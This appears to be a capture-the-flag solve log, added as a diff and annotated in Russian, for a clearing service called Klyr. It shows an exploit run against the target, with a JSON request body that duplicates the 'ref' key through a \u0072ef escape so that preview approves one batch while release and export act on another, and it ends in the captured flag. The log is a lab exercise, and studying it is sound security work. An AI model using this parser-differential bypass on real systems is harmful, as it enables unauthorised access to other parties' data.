@@ -1,0 +1,78 @@
+$ sha256sum source.zip
+1f554c57a2def5cfa652bbc46265de7f11c7cadb62972b242d850a9cf678f795  source.zip   (16 470 Б)
+
+### состав архива (12 файлов, 84 КБ, ELF нет)
+clearing/{__init__,catalog,errors,http,intake,receipts,server,vault,workflows}.py
+web/index.html  web/assets/{app.css,app.js}
+
+### flag-sweep (дешёвый шаг первым)
+$ grep -rEao 'CTF365\{[^}]{1,200}\}' work/            # пусто
+$ find work/ -type f -exec sh -c 'strings -el "$1" | grep -aoE "CTF365\{[^}]{1,200}\}"' _ {} \;   # пусто
+$ printf 'CTF365{TESTCONTROL}' | grep -oE 'CTF365\{[^}]{1,200}\}'
+CTF365{TESTCONTROL}                                     # контроль регэкспа пройден, пусто — честно
+
+### проверка разности парсеров и edge_precheck на выданном коде
+$ python3 (импортируем clearing.intake)
+вхождений литерала "ref": -> 1
+policy_view (первый)     -> {'ref': 'JRN-2610-081'}
+processing_view (послед) -> {'ref': 'JRN-2610-084'}
+edge_precheck: ПРОПУСКАЕТ
+
+### локальный прогон всей цепочки (сервер тот же, флаг подставной)
+=== сервер локально ===
+INFO Klyr Edge listening on 0.0.0.0:5099
+--- preview: HTTP 200
+preview показывает разрешение на: JRN-2610-081
+receipt выпущен на пакет: JRN-2610-084
+--- endorsement: HTTP 200
+--- release: HTTP 200
+release выдан на: JRN-2610-084
+--- export: HTTP 200
+   "review": {"state": "reconciled", "control_mark": "CTF365{LOCAL_TEST_NOT_REAL}"}
+=== ФЛАГ ===
+CTF365{LOCAL_TEST_NOT_REAL}
+EXIT=0
+
+### прогон против цели
+$ python3 exploit.py
+=== 0. health ===
+{"service": "klyr", "status": "ok"}
+
+=== 1. preview: дубль ключа через \u0072ef ===
+тело: {"case_ref":"CASE-2026-00123","context":{"channel":"partner_portal","operation":"preview"},"selection":{"layout":"digest","batch":{"ref":"JRN-2610-081","\u0072ef":"JRN-2610-084"}}}
+--- preview: HTTP 200
+preview показывает разрешение на: JRN-2610-081
+receipt выпущен на пакет: JRN-2610-084
+
+=== 2. endorsement партнёрского пакета (тот же window) ===
+--- endorsement: HTTP 200
+
+=== 3. release: join preview(внутренний) + endorsement(партнёрский) ===
+--- release: HTTP 200
+release выдан на: JRN-2610-084
+
+=== 4. export документа внутреннего пакета ===
+--- export: HTTP 200
+{
+ "status": "exported",
+ "export_id": "EXP-1DA73564E7C313F2",
+ "artifact": {
+  "name": "JRN-2610-084/handover.json",
+  "content_type": "application/json",
+  "document": {
+   "batch_ref": "JRN-2610-084",
+   "case_ref": "CASE-2026-00123",
+   "control_reference": "CTL-2610-084",
+   "route": "operations-corridor",
+   "checkpoint": "closing-window",
+   "review": {
+    "state": "reconciled",
+    "control_mark": "CTF365{pr3v13w_1s_n0t_r3l34s3_4uth}"
+   }
+  }
+ }
+}
+
+=== ФЛАГ ===
+CTF365{pr3v13w_1s_n0t_r3l34s3_4uth}
+EXIT=0
